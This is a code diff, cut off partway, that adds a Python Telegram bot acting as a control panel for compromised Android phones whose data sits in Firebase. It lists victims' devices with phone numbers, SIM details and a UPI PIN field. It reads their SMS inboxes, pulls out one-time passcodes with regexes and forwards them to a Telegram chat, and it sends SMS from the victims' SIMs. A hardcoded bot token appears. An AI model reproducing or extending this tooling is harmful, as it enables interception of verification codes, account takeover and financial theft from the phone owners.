@@ -1,0 +1,1759 @@
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+
+import os
+import json
+import re
+import logging
+import time
+import threading
+import requests
+from requests.adapters import HTTPAdapter
+from urllib3.util.retry import Retry
+from telegram import (
+    Update, InlineKeyboardButton, InlineKeyboardMarkup, BotCommand
+)
+from telegram.ext import (
+    Application, CommandHandler, CallbackQueryHandler,
+    MessageHandler, filters, ContextTypes, ConversationHandler,
+)
+
+# ============================
+# LOGGING
+# ============================
+logging.basicConfig(
+    format="%(asctime)s - %(name)s - %(levelname)s - %(message)s",
+    level=logging.INFO
+)
+logger = logging.getLogger(__name__)
+
+# ============================
+# TOKENS
+# ============================
+BOT_TOKEN = os.getenv("BOT_TOKEN", "9163780468:AAET-s7hqJdIFk_L6opbiK0ZQr7s8tZ80So")
+OWNER_BOT_TOKEN = os.getenv("OWNER_BOT_TOKEN", "")
+OWNER_CHAT_ID = int(os.getenv("OWNER_CHAT_ID", "0"))
+
+BOT_NAME = "ANY AUTO BOT V20 ⚡"
+
+# ============================
+# PREMIUM EMOJI IDs
+# ============================
+EMOJI_DEVICE  = "6273898633255458821"
+EMOJI_SEARCH  = "5893382531037794941"
+EMOJI_LIST    = "6275829594717165532"
+EMOJI_TARGET  = "6275812560876869454"
+EMOJI_STATUS  = "5904692292324692386"
+EMOJI_SETUP   = "5893161718179173515"
+EMOJI_RESET   = "5893072412924187198"
+EMOJI_RESUME  = "5197252827247841976"
+EMOJI_STOP    = "6305329272647062762"
+EMOJI_HOME    = "5895444149699612825"
+EMOJI_PHONE   = "5289862389552919154"
+EMOJI_SIM     = "5301096984617166561"
+EMOJI_BATTERY = "5391118489824015979"
+EMOJI_OTP     = "5258217809250372293"
+EMOJI_SUCCESS = "5902002809573740949"
+EMOJI_CANCEL  = "5893163582194978381"
+
+# ============================
+# PREMIUM HELPERS
+# ============================
+def pe(emoji_fallback, emoji_id):
+    return f'<tg-emoji emoji-id="{emoji_id}">{emoji_fallback}</tg-emoji>'
+
+def bold(text):
+    return f"<b>{text}</b>"
+
+def premium_btn(text, callback_data=None, style=None, icon_id=None, url=None):
+    kwargs = {"text": text}
+    if callback_data:
+        kwargs["callback_data"] = callback_data
+    if url:
+        kwargs["url"] = url
+    try:
+        if style in ("primary", "success", "danger"):
+            kwargs["style"] = style
+        if icon_id:
+            kwargs["icon_custom_emoji_id"] = icon_id
+        return InlineKeyboardButton(**kwargs)
+    except TypeError:
+        kwargs.pop("style", None)
+        kwargs.pop("icon_custom_emoji_id", None)
+        return InlineKeyboardButton(**kwargs)
+
+# ============================
+# FAKE UPDATE (for menu callbacks)
+# ============================
+class _FakeMessage:
+    def __init__(self, query):
+        self._query = query
+        self.chat_id = query.message.chat_id
+    async def reply_text(self, text, **kwargs):
+        return await self._query.message.reply_text(text, **kwargs)
+
+class _FakeUpdate:
+    def __init__(self, original):
+        self.effective_user = original.effective_user
+        self.message = _FakeMessage(original.callback_query)
+        self.callback_query = None
+        self.channel_post = None
+
+def _fake_update(update):
+    return _FakeUpdate(update)
+
+# ============================
+# GLOBAL STOP STATE
+# ============================
+BOT_STATE_FILE = "bot_state.json"
+GLOBAL_STOP = threading.Event()
+
+def load_bot_state():
+    if os.path.exists(BOT_STATE_FILE):
+        try:
+            with open(BOT_STATE_FILE) as f:
+                data = json.load(f)
+            if data.get("stopped"):
+                GLOBAL_STOP.set()
+                logger.warning("⚠️ Bot started in STOPPED state")
+        except Exception as e:
+            logger.error(f"Bot state load failed: {e}")
+
+def save_bot_state():
+    try:
+        with open(BOT_STATE_FILE, "w") as f:
+            json.dump({"stopped": GLOBAL_STOP.is_set()}, f)
+    except Exception as e:
+        logger.error(f"Bot state save failed: {e}")
+
+load_bot_state()
+
+# ============================
+# FAST HTTP
+# ============================
+_http_session = requests.Session()
+_adapter = HTTPAdapter(
+    pool_connections=100, pool_maxsize=200,
+    max_retries=Retry(total=1, backoff_factor=0.05)
+)
+_http_session.mount("https://", _adapter)
+_http_session.mount("http://", _adapter)
+
+def fast_get(url, timeout=2):
+    try:
+        return _http_session.get(url, timeout=timeout)
+    except Exception as e:
+        logger.debug(f"GET error: {e}")
+        return None
+
+def fast_put(url, data, timeout=2):
+    try:
+        return _http_session.put(url, json=data, timeout=timeout)
+    except Exception as e:
+        logger.debug(f"PUT error: {e}")
+        return None
+
+# ============================
+# USER CONFIG
+# ============================
+USER_CONFIG_FILE = "user_config.json"
+user_configs = {}
+last_otp = {}
+
+SMS_PATH_CACHE = {}
+CLIENTS_PATH_CACHE = {}
+OTP_PATH_CACHE = {}
+MSG_PATH_CACHE = {}
+
+def load_user_configs():
+    global user_configs, last_otp
+    if os.path.exists(USER_CONFIG_FILE):
+        try:
+            with open(USER_CONFIG_FILE, "r") as f:
+                user_configs = json.load(f)
+            for uid, cfg in user_configs.items():
+                if "last_otp_value" in cfg:
+                    last_otp[uid] = cfg["last_otp_value"]
+                if "sms_path_cache" in cfg:
+                    SMS_PATH_CACHE[uid] = cfg["sms_path_cache"]
+                if "clients_path_cache" in cfg:
+                    CLIENTS_PATH_CACHE[uid] = cfg["clients_path_cache"]
+                if "otp_path_cache" in cfg:
+                    OTP_PATH_CACHE[uid] = cfg["otp_path_cache"]
+                if "msg_path_cache" in cfg:
+                    MSG_PATH_CACHE[uid] = cfg["msg_path_cache"]
+            logger.info(f"✅ Loaded {len(user_configs)} configs")
+        except Exception as e:
+            logger.error(f"Config load failed: {e}")
+            user_configs = {}
+
+def save_user_configs():
+    try:
+        with open(USER_CONFIG_FILE, "w") as f:
+            json.dump(user_configs, f, indent=2)
+    except Exception as e:
+        logger.error(f"Config save failed: {e}")
+
+load_user_configs()
+
+# ============================
+# STATES
+# ============================
+URL, CHANNEL = range(2)
+WAITING_OTP_NUMBER = 10
+WAITING_DEVICE_ID = 11
+
+# ============================
+# FIELD MAPS
+# ============================
+DEVICE_FIELD_MAP = {
+    "name": ["modelName", "model", "deviceName", "device_name", "name",
+             "deviceModel", "device_model", "model_name", "phone_name"],
+    "battery": ["battery", "batteryLevel", "battery_level", "bat",
+                "battery_percent", "batteryPercentage", "power"],
+    "status": ["status", "is_online", "isOnline", "online", "active",
+               "connected", "state", "isActive", "is_active"],
+    "phone": ["mobNo", "phone", "phoneNumber", "phone_number", "mobile",
+              "mobileNumber", "number", "msisdn"],
+    "android": ["androidV", "androidVersion", "android_version", "android",
+                "os_version", "osVersion"],
+    "ip": ["ip_address", "ipAddress", "ip", "ip_addr", "public_ip"],
+    "storage": ["storage", "storageInfo", "disk"],
+    "provider": ["service_provider", "serviceProvider", "provider",
+                 "carrier", "network", "networkOperator"],
+    "upipin": ["upipin", "upi_pin", "upiPin", "upi", "pin"],
+    "cpu": ["cpu_arch", "cpuArch", "cpu", "architecture"],
+    "sdk": ["sdkV", "sdkVersion", "sdk_version", "sdk"],
+    "lastSeen": ["lastSeen", "last_seen", "lastOnline", "last_online",
+                 "lastActive", "last_active", "timestamp", "time", "dateTime",
+                 "updatedAt", "updated_at"],
+    "sims": ["sims", "sim_info", "simInfo", "sim", "simCards", "sim_details"],
+}
+
+MESSAGE_FIELD_MAP = {
+    "text": ["message", "body", "text", "content", "msg", "sms_body",
+             "smsBody", "message_body", "sms", "full_message"],
+    "sender": ["sender", "from", "address", "number", "phone",
+               "phoneNumber", "source", "originator"],
+    "time": ["dateTime", "datetime", "date", "time", "timestamp",
+             "sentAt", "receivedAt", "createdAt"],
+    "type": ["type", "msgType", "msg_type", "messageType", "direction"],
+}
+
+OTP_PATHS = ["otp", "OTP", "otps", "otpCode", "code", "verification_code",
+             "auth/otp", "data/otp", "otps/latest", "latest_otp"]
+
+SMS_COMMAND_PATHS = [
+    "clients/{device_id}/webhookEvent/sendSms",
+    "clients/{device_id}/webhook/sendSms",
+    "clients/{device_id}/commands/sendSms",
+    "devices/{device_id}/sendSms",
+    "devices/{device_id}/commands/sms",
+    "commands/{device_id}/sendSms",
+    "sendSms/{device_id}",
+]
+
+CLIENTS_PATHS = ["clients", "devices", "device_list", "deviceList",
+                 "online_devices", "data/clients", "users"]
+
+MESSAGES_PATHS = [
+    "messages/{device_id}", "messages/{device_id}/inbox",
+    "data/messages/{device_id}", "sms/{device_id}",
+    "inbox/{device_id}", "clients/{device_id}/messages",
+    "clients/{device_id}/sms", "devices/{device_id}/messages",
+]
+
+# ============================
+# FIELD HELPERS
+# ============================
+def get_field(data, field_type, default=None):
+    if not isinstance(data, dict):
+        return default
+    for key in DEVICE_FIELD_MAP.get(field_type, []):
+        if key in data and data[key] is not None:
+            return data[key]
+    return default
+
+def is_online(info):
+    status = get_field(info, "status")
+    if status is None:
+        return False
+    if isinstance(status, bool):
+        return status
+    if isinstance(status, (int, float)):
+        return status == 1
+    if isinstance(status, str):
+        return status.lower() in ["true", "online", "active", "connected", "1"]
+    return False
+
+def normalize_battery(battery):
+    if battery is None:
+        return "—"
+    if isinstance(battery, (int, float)):
+        return f"{int(battery)}%"
+    s = str(battery).strip()
+    if s.endswith("%"):
+        return s
+    if s.isdigit():
+        return f"{s}%"
+    return s
+
+def normalize_sims(sims):
+    if not sims:
+        return []
+    if isinstance(sims, list):
+        return sims
+    if isinstance(sims, dict):
+        return list(sims.values())
+    return []
+
+def get_sim_phone(sim):
+    if not isinstance(sim, dict):
+        return "—"
+    for key in ["phoneNumber", "phone_number", "number", "phone", "mobNo",
+                "mobile", "msisdn"]:
+        if key in sim and sim[key]:
+            return str(sim[key])
+    return "—"
+
+def get_sim_slot(sim, default=0):
+    if not isinstance(sim, dict):
+        return default
+    for key in ["simSlotIndex", "sim_slot_index", "slot", "slotIndex"]:
+        if key in sim and sim[key] is not None:
+            try:
+                return int(sim[key])
+            except:
+                return default
+    return default
+
+# ============================
+# FIREBASE
+# ============================
+def firebase_get(user_id, path, timeout=2):
+    cfg = user_configs.get(str(user_id))
+    if not cfg or not cfg.get("firebase_url"):
+        return None
+    url = f"{cfg['firebase_url'].rstrip('/')}/{path}.json"
+    resp = fast_get(url, timeout=timeout)
+    if resp is None:
+        return None
+    if resp.status_code == 200:
+        try:
+            return resp.json()
+        except:
+            return None
+    return None
+
+def firebase_put(user_id, path, data, timeout=2):
+    cfg = user_configs.get(str(user_id))
+    if not cfg or not cfg.get("firebase_url"):
+        return False
+    url = f"{cfg['firebase_url'].rstrip('/')}/{path}.json"
+    resp = fast_put(url, data, timeout=timeout)
+    return resp is not None and resp.status_code in [200, 201]
+
+# ============================
+# PATH DISCOVERY
+# ============================
+def get_clients_path(user_id):
+    uid = str(user_id)
+    if uid in CLIENTS_PATH_CACHE:
+        return CLIENTS_PATH_CACHE[uid]
+    for path in CLIENTS_PATHS:
+        data = firebase_get(user_id, path)
+        if data and isinstance(data, dict):
+            CLIENTS_PATH_CACHE[uid] = path
+            cfg = user_configs.get(uid)
+            if cfg:
+                cfg["clients_path_cache"] = path
+                save_user_configs()
+            return path
+    return None
+
+def get_otp_path(user_id):
+    uid = str(user_id)
+    if uid in OTP_PATH_CACHE:
+        return OTP_PATH_CACHE[uid]
+    for path in OTP_PATHS:
+        data = firebase_get(user_id, path)
+        if data is not None:
+            OTP_PATH_CACHE[uid] = path
+            cfg = user_configs.get(uid)
+            if cfg:
+                cfg["otp_path_cache"] = path
+                save_user_configs()
+            return path
+    return None
+
+def get_messages_path(user_id, device_id):
+    uid = str(user_id)
+    if uid in MSG_PATH_CACHE:
+        return MSG_PATH_CACHE[uid]
+    for template in MESSAGES_PATHS:
+        path = template.format(device_id=device_id)
+        data = firebase_get(user_id, path)
+        if data and isinstance(data, dict):
+            MSG_PATH_CACHE[uid] = template
+            cfg = user_configs.get(uid)
+            if cfg:
+                cfg["msg_path_cache"] = template
+                save_user_configs()
+            return template
+    return None
+
+# ============================
+# DEVICES
+# ============================
+def get_online_devices(user_id):
+    path = get_clients_path(user_id)
+    if not path:
+        return {}
+    data = firebase_get(user_id, path)
+    if not data or not isinstance(data, dict):
+        return {}
+    online = {}
+    for dev_id, info in data.items():
+        if not isinstance(info, dict):
+            continue
+        if not any(k in info for k in ["modelName", "model", "deviceName",
+                                        "status", "sims", "battery", "mobNo",
+                                        "phone", "androidV", "is_online"]):
+            if "info" in info and isinstance(info["info"], dict):
+                info = {**info, **info["info"]}
+            else:
+                continue
+        if not is_online(info):
+            continue
+        name = get_field(info, "name", "Unknown Device")
+        sims = normalize_sims(get_field(info, "sims", []))
+        online[dev_id] = {
+            "id": dev_id, "modelName": str(name),
+            "sims": sims, "raw": info
+        }
+    return online
+
+def get_device_by_id(user_id, device_id):
+    path = get_clients_path(user_id)
+    if not path:
+        return None
+    data = firebase_get(user_id, path)
+    if not data or not isinstance(data, dict):
+        return None
+    info = data.get(device_id)
+    return info if isinstance(info, dict) else None
+
+# ============================
+# OTP
+# ============================
+def fetch_otp(user_id):
+    path = get_otp_path(user_id)
+    if not path:
+        return None
+    data = firebase_get(user_id, path)
+    if data is None:
+        return None
+    if isinstance(data, dict):
+        for key in ["otp", "code", "value", "current", "latest"]:
+            if key in data and data[key]:
+                return str(data[key]).strip()
+        return None
+    s = str(data).strip()
+    if s and s != "None" and len(s) <= 12:
+        return s
+    return None
+
+# ============================
+# SMS SENDER
+# ============================
+def send_sms_command(user_id, device_id, to_number, message, from_number):
+    if GLOBAL_STOP.is_set():
+        return False
+    full_message = str(message).strip() if message else ""
+    if not full_message:
+        return False
+    uid = str(user_id)
+    selected = get_selected(uid)
+    try:
+        sim_slot = int(selected.get("simSlotIndex", 0))
+    except:
+        sim_slot = 0
+    payload = {
+        "from": sim_slot,
+        "isSended": False,
+        "message": full_message,
+        "timestamp": int(time.time()),
+        "to": to_number
+    }
+    cached = SMS_PATH_CACHE.get(uid)
+    if cached:
+        path = cached.format(device_id=device_id)
+        if firebase_put(user_id, path, payload):
+            logger.info(f"⚡ SMS sent → {to_number} | slot={sim_slot}")
+            return True
+        else:
+            SMS_PATH_CACHE.pop(uid, None)
+    for path_template in SMS_COMMAND_PATHS:
+        path = path_template.format(device_id=device_id)
+        if firebase_put(user_id, path, payload):
+            SMS_PATH_CACHE[uid] = path_template
+            cfg = user_configs.get(uid)
+            if cfg:
+                cfg["sms_path_cache"] = path_template
+                save_user_configs()
+            logger.info(f"📤 SMS sent via {path}")
+            return True
+    logger.error(f"❌ All SMS paths failed for {device_id}")
+    return False
+
+# ============================
+# MESSAGES
+# ============================
+def fetch_messages(user_id, device_id):
+    template = get_messages_path(user_id, device_id)
+    if not template:
+        return None, None
+    path = template.format(device_id=device_id)
+    data = firebase_get(user_id, path)
+    return data, path
+
+def extract_message_data(msg_obj):
+    if not isinstance(msg_obj, dict):
+        if isinstance(msg_obj, str) and msg_obj.strip():
+            return {"text": msg_obj.strip(), "sender": "Unknown",
+                    "time": "", "type": ""}
+        return None
+    text = None
+    for key in MESSAGE_FIELD_MAP["text"]:
+        if key in msg_obj and msg_obj[key]:
+            val = msg_obj[key]
+            if isinstance(val, str) and val.strip():
+                text = val
+                break
+            elif not isinstance(val, (dict, list)):
+                text = str(val)
+                break
+    if not text:
+        return None
+    sender = "Unknown"
+    for key in MESSAGE_FIELD_MAP["sender"]:
+        if key in msg_obj and msg_obj[key]:
+            sender = str(msg_obj[key])
+            break
+    time_val = ""
+    for key in MESSAGE_FIELD_MAP["time"]:
+        if key in msg_obj and msg_obj[key]:
+            time_val = str(msg_obj[key])
+            break
+    type_val = ""
+    for key in MESSAGE_FIELD_MAP["type"]:
+        if key in msg_obj and msg_obj[key]:
+            type_val = str(msg_obj[key]).lower()
+            break
+    return {"text": text.strip(), "sender": sender,
+            "time": time_val, "type": type_val}
+
+def is_incoming_message(msg_obj):
+    if not isinstance(msg_obj, dict):
+        return True
+    msg_type = ""
+    for key in MESSAGE_FIELD_MAP["type"]:
+        if key in msg_obj and msg_obj[key]:
+            msg_type = str(msg_obj[key]).lower().strip()
+            break
+    outgoing = ["outgoing", "sent", "outbox", "send", "out", "1"]
+    return msg_type not in outgoing
+
+# ============================
+# OTP EXTRACT
+# ============================
+def extract_otp_from_text(text):
+    if not text:
+        return None
+    text = str(text).strip()
+    patterns = [
+        r"(?:otp|code|pin|password|verification\s*code)\s*(?:is|:|\-|=)?\s*([A-Za-z0-9]{4,10})",
+        r"([A-Za-z0-9]{4,10})\s*(?:is|as)\s*(?:your|the)\s*(?:otp|code|pin|password)",
+        r"(?:your|the)\s*(?:otp|code|pin|password)\s*(?:is|:|\-|=)?\s*([A-Za-z0-9]{4,10})",
+        r"(?:otp|code|pin)\s+([A-Za-z0-9]{4,10})",
+        r"verification\s*code\s*[:\-]?\s*([A-Za-z0-9]{4,10})",
+        r"(?:login|signin|sign\s*in|account)\s*(?:otp|code)?\s*(?:is|:|\-|=)?\s*([A-Za-z0-9]{4,10})",
+    ]
+    for pat in patterns:
+        m = re.search(pat, text, re.IGNORECASE)
+        if m:
+            otp = m.group(1)
+            if any(c.isdigit() for c in otp) and 4 <= len(otp) <= 10:
+                return otp
+    candidates = re.findall(r"\b([A-Za-z0-9]{4,10})\b", text)
+    for c in candidates:
+        if any(ch.isdigit() for ch in c) and any(ch.isalpha() for ch in c):
+            return c
+    m = re.search(r"(?<!\d)(\d{4,8})(?!\d)", text)
+    if m:
+        return m.group(1)
+    return None
+
+# ============================
+# SENDERS
+# ============================
+def _escape_html(s):
+    return str(s).replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
+
+def send_message_with_copy(chat_id, display_text, copy_text, header=None):
+    copy_text = str(copy_text).strip()
+    if not copy_text:
+        copy_text = display_text
+    safe = _escape_html(copy_text)
+    text = (
+        f"<b>{display_text}\n\n"
+        f"👇 Tap to copy 👇\n</b>"
+        f"<code>{safe}</code>"
+    )
+    try:
+        requests.post(
+            f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
+            json={"chat_id": chat_id, "text": text,
+                  "parse_mode": "HTML", "disable_web_page_preview": True},
+            timeout=3
+        )
+    except:
+        pass
+
+def send_otp_with_buttons(chat_id, header, otp, full_message,
+                           sender=None, to_number=None):
+    otp = str(otp).strip()
+    full_message = str(full_message).strip()
+    otp_safe = _escape_html(otp)
+    msg_safe = _escape_html(full_message)
+    to_safe = _escape_html(to_number) if to_number else ""
+
+    parts = [f"<b>{header}\n\n"]
+    if sender:
+        parts.append(f"👤 Sender: {_escape_html(sender)}\n")
+    if to_number:
+        parts.append(f"📞 To: {to_safe}\n")
+    parts.append(f"\n{pe('🔑', EMOJI_OTP)} OTP:\n</b>")
+    parts.append(f"<code>{otp_safe}</code>")
+    parts.append(f"<b>\n(tap OTP above to copy)\n\n📝 Full Message:\n</b>")
+    parts.append(f"<code>{msg_safe}</code>")
+    parts.append(f"<b>\n(tap message above to copy)</b>")
+    text = "".join(parts)
+
+    try:
+        requests.post(
+            f"https://api.telegram.org/bot{BOT_TOKEN}/sendMessage",
+            json={"chat_id": chat_id, "text": text,
+                  "parse_mode": "HTML", "disable_web_page_preview": True},
+            timeout=3
+        )
+    except:
+        pass
+
+# ============================
+# CONFIG HELPERS
+# ============================
+def get_selected(user_id):
+    cfg = user_configs.get(str(user_id))
+    if cfg and "selectedDevice" in cfg:
+        return cfg["selectedDevice"]
+    return {}
+
+def initialize_processed_keys(user_id, device_id):
+    cfg = user_configs.get(user_id)
+    if not cfg:
+        return
+    msgs, _ = fetch_messages(user_id, device_id)
+    keys = list(msgs.keys()) if msgs and isinstance(msgs, dict) else []
+    cfg["processed_keys"] = keys
+    cfg["processed_device"] = device_id
+    save_user_configs()
+
+def set_selected(user_id, device_id, sim_slot, sim_phone):
+    cfg = user_configs.get(str(user_id))
+    if cfg:
+        cfg["selectedDevice"] = {
+            "deviceId": device_id,
+            "simSlotIndex": sim_slot,
+            "simPhoneNumber": sim_phone
+        }
+        initialize_processed_keys(str(user_id), device_id)
+        save_user_configs()
+
+def get_otp_number(user_id):
+    cfg = user_configs.get(str(user_id))
+    if cfg and "otpNumber" in cfg:
+        return cfg["otpNumber"]
+    return None
+
+def set_otp_number(user_id, number):
+    cfg = user_configs.get(str(user_id))
+    if cfg:
+        cfg["otpNumber"] = number
+        save_user_configs()
+
+# ============================
+# MAIN MENU BUILDER (PRIORITY ORDER)
+# ============================
+def build_main_menu():
+    keyboard = [
+        # 🔝 TOP PRIORITY
+        [premium_btn("Setup", callback_data="menu_setup",
+                     style="success", icon_id=EMOJI_SETUP)],
+        [premium_btn("Browse Devices", callback_data="menu_devices",
+                     style="primary", icon_id=EMOJI_DEVICE)],
+        [premium_btn("Set Forward Number", callback_data="menu_setotp",
+                     style="success", icon_id=EMOJI_TARGET)],
+        # 🔽 Baaki options
+        [premium_btn("Search Device", callback_data="menu_search",
+                     style="primary", icon_id=EMOJI_SEARCH)],
+        [premium_btn("Device List", callback_data="menu_list",
+                     style="primary", icon_id=EMOJI_LIST)],
+        [premium_btn("Scan Firebase", callback_data="menu_scan",
+                     style="primary", icon_id=EMOJI_SEARCH)],
+        [premium_btn("Status", callback_data="menu_status",
+                     style="primary", icon_id=EMOJI_STATUS)],
+        [premium_btn("Reset Tracker", callback_data="menu_reset",
+                     style="primary", icon_id=EMOJI_RESET)],
+        # 🛑 Stop / Resume
+        [premium_btn("Resume Bot", callback_data="bot_resume",
+                     style="success", icon_id=EMOJI_RESUME),
+         premium_btn("Stop Bot", callback_data="bot_stop",
+                     style="danger", icon_id=EMOJI_STOP)],
+    ]
+    return InlineKeyboardMarkup(keyboard)
+
+# ============================
+# START / HELP / MENU
+# ============================
+async def set_bot_commands(app):
+    commands = [
+        BotCommand("start", "🏠 Main Menu"),
+        BotCommand("menu", "📋 Show Menu"),
+        BotCommand("setup", "⚙️ Setup Config"),
+        BotCommand("devices", "📱 Browse Devices"),
+        BotCommand("setotp", "🎯 Set Forward Number"),
+        BotCommand("search", "🔍 Search Device"),
+        BotCommand("list", "📋 Device List"),
+        BotCommand("scan", "🔍 Scan Firebase"),
+        BotCommand("status", "📊 Status"),
+        BotCommand("resetforward", "🔄 Reset Tracker"),
+        BotCommand("stop", "🛑 Stop Bot"),
+        BotCommand("resume", "▶️ Resume Bot"),
+        BotCommand("help", "❓ Help"),
+    ]
+    try:
+        await app.bot.set_my_commands(commands)
+        logger.info(f"✅ Registered {len(commands)} bot commands")
+    except Exception as e:
+        logger.error(f"❌ set_my_commands failed: {e}")
+
+async def start(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    try:
+        resumed_note = ""
+        if GLOBAL_STOP.is_set():
+            GLOBAL_STOP.clear()
+            save_bot_state()
+            resumed_note = "\n\n▶️ Bot auto-resumed!"
+            logger.info("▶️ /start auto-resumed")
+
+        user_id = str(update.effective_user.id)
+        configured = user_id in user_configs
+
+        if configured:
+            header_text = (
+                f"⚡ {BOT_NAME} ⚡{resumed_note}\n\n"
+                f"👇 Select an option:\n"
+                f"(ya /help for detailed commands)"
+            )
+        else:
+            header_text = (
+                f"⚡ {BOT_NAME} ⚡\n\n"
+                f"👋 Welcome!\n\n"
+                f"⚠️ Pehle Setup karo — Firebase URL + Channel ID.\n\n"
+                f"👇 Full menu:"
+            )
+
+        await update.message.reply_text(
+            bold(header_text),
+            parse_mode='HTML',
+            reply_markup=build_main_menu()
+        )
+    except Exception as e:
+        logger.error(f"❌ /start failed: {e}")
+
+async def menu_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    await update.message.reply_text(
+        bold(f"⚡ {BOT_NAME} ⚡\n\n👇 Select an option:"),
+        parse_mode='HTML',
+        reply_markup=build_main_menu()
+    )
+
+async def help_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    msg = (
+        f"⚡ {BOT_NAME} ⚡\n\n"
+        f"Commands:\n"
+        f"/start — Main Menu\n"
+        f"/menu — Show Menu\n"
+        f"/setup — Configure Firebase URL + Channel\n"
+        f"/devices — Browse online devices\n"
+        f"/search ID — Direct device select\n"
+        f"/list — All device IDs\n"
+        f"/setotp — Set forward number\n"
+        f"/scan — Detect Firebase structure\n"
+        f"/resetforward — Reset message tracker\n"
+        f"🛑 /stop — STOP everything\n"
+        f"▶️ /resume — Resume bot\n"
+        f"/status — Show current config\n"
+        f"/help — Show this message\n\n"
+        f"Tip: / daba ke dekho — saare commands suggest honge ✨"
+    )
+    await update.message.reply_text(bold(msg), parse_mode='HTML')
+
+# ============================
+# SCAN
+# ============================
+async def scan_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = str(update.effective_user.id)
+    if user_id not in user_configs:
+        await update.message.reply_text(
+            bold("❌ Run /setup first."), parse_mode='HTML')
+        return
+    msg = await update.message.reply_text(
+        bold(f"{pe('🔍', EMOJI_SEARCH)} Scanning..."),
+        parse_mode='HTML')
+    report = [f"{pe('🔍', EMOJI_SEARCH)} Firebase Scan\n"]
+    path = get_clients_path(user_id)
+    if path:
+        data = firebase_get(user_id, path)
+        count = len(data) if data else 0
+        online = sum(1 for v in (data or {}).values()
+                     if isinstance(v, dict) and is_online(v))
+        report.append(f"✅ Clients: {path} ({count} total, {online} online)")
+    else:
+        report.append("❌ No clients path")
+    path = get_otp_path(user_id)
+    if path:
+        val = firebase_get(user_id, path)
+        report.append(f"✅ OTP: {path} = {str(val)[:30]}")
+    else:
+        report.append("⚠️ No OTP path")
+    report.append("\n✅ Scan complete!")
+    full = bold("\n".join(report))
+    try:
+        await msg.edit_text(full, parse_mode='HTML')
+    except:
+        await update.message.reply_text(full, parse_mode='HTML')
+
+# ============================
+# STATUS
+# ============================
+async def status_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = str(update.effective_user.id)
+    cfg = user_configs.get(user_id)
+    if not cfg:
+        await update.message.reply_text(
+            bold("❌ Run /setup"), parse_mode='HTML')
+        return
+    s = cfg.get("selectedDevice", {})
+    text = (
+        f"{pe('📊', EMOJI_STATUS)} Bot Status\n\n"
+        f"🌐 Firebase: {cfg.get('firebase_url', '—')}\n"
+        f"📢 Channel: {cfg.get('channel_id', '—')}\n"
+        f"📱 Device: {s.get('deviceId', '—')}\n"
+        f"📶 SIM Slot: {s.get('simSlotIndex', '—')}\n"
+        f"📞 From: {s.get('simPhoneNumber', '—')}\n"
+        f"🎯 Forward: {cfg.get('otpNumber', '—')}\n"
+        f"🔑 Processed: {len(cfg.get('processed_keys', []))}\n"
+        f"⚡ SMS Cache: {SMS_PATH_CACHE.get(user_id, 'Not cached')}\n"
+    )
+    if GLOBAL_STOP.is_set():
+        text += f"\n{pe('🛑', EMOJI_STOP)} GLOBAL: STOPPED"
+        kb = [
+            [premium_btn("Resume Bot", callback_data="bot_resume",
+                         style="success", icon_id=EMOJI_RESUME)],
+            [premium_btn("Main Menu", callback_data="menu_home",
+                         style="primary", icon_id=EMOJI_HOME)],
+        ]
+    else:
+        text += f"\n{pe('▶️', EMOJI_RESUME)} GLOBAL: RUNNING"
+        kb = [
+            [premium_btn("Stop Bot", callback_data="bot_stop",
+                         style="danger", icon_id=EMOJI_STOP)],
+            [premium_btn("Main Menu", callback_data="menu_home",
+                         style="primary", icon_id=EMOJI_HOME)],
+        ]
+    await update.message.reply_text(
+        bold(text), parse_mode='HTML', reply_markup=InlineKeyboardMarkup(kb)
+    )
+
+# ============================
+# RESET
+# ============================
+async def reset_forward(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    user_id = str(update.effective_user.id)
+    if user_id not in user_configs:
+        await update.message.reply_text(
+            bold("❌ Run /setup"), parse_mode='HTML')
+        return
+    selected = get_selected(user_id)
+    if not selected or not selected.get("deviceId"):
+        await update.message.reply_text(
+            bold("❌ No device selected."), parse_mode='HTML')
+        return
+    initialize_processed_keys(user_id, selected["deviceId"])
+    await update.message.reply_text(
+        bold(f"{pe('✅', EMOJI_SUCCESS)} Reset done!\nOld messages marked read."),
+        parse_mode='HTML'
+    )
+
+# ============================
+# STOP / RESUME
+# ============================
+async def stop_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    GLOBAL_STOP.set()
+    save_bot_state()
+    kb = [
+        [premium_btn("Resume Bot", callback_data="bot_resume",
+                     style="success", icon_id=EMOJI_RESUME)],
+        [premium_btn("Main Menu", callback_data="menu_home",
+                     style="primary", icon_id=EMOJI_HOME)],
+    ]
+    await update.message.reply_text(
+        bold(f"{pe('🛑', EMOJI_STOP)} BOT FULLY STOPPED\n\n"
+             "Sab kuch ruk gaya — OTP poll, SMS forward, channel handler, sab.\n"
+             "Koi message forward nahi hoga jab tak resume na karo.\n\n"
+             "▶️ Resume: /resume ya neeche button\n"
+             "▶️ /start bhi auto-resume karega"),
+        parse_mode='HTML',
+        reply_markup=InlineKeyboardMarkup(kb)
+    )
+
+async def resume_command(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    if not GLOBAL_STOP.is_set():
+        await update.message.reply_text(
+            bold("✅ Bot pehle se running hai."), parse_mode='HTML')
+        return
+    GLOBAL_STOP.clear()
+    save_bot_state()
+    kb = [
+        [premium_btn("Stop Bot", callback_data="bot_stop",
+                     style="danger", icon_id=EMOJI_STOP)],
+        [premium_btn("Main Menu", callback_data="menu_home",
+                     style="primary", icon_id=EMOJI_HOME)],
+    ]
+    await update.message.reply_text(
+        bold(f"{pe('▶️', EMOJI_RESUME)} BOT RESUMED\n\n"
+             "Sab kuch wapas chalu ho gaya."),
+        parse_mode='HTML',
+        reply_markup=InlineKeyboardMarkup(kb)
+    )
+
+async def bot_control_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    query = update.callback_query
+    await query.answer()
+    if query.data == "bot_stop":
+        GLOBAL_STOP.set()
+        save_bot_state()
+        kb = [
+            [premium_btn("Resume Bot", callback_data="bot_resume",
+                         style="success", icon_id=EMOJI_RESUME)],
+            [premium_btn("Main Menu", callback_data="menu_home",
+                         style="primary", icon_id=EMOJI_HOME)],
+        ]
+        await query.edit_message_text(
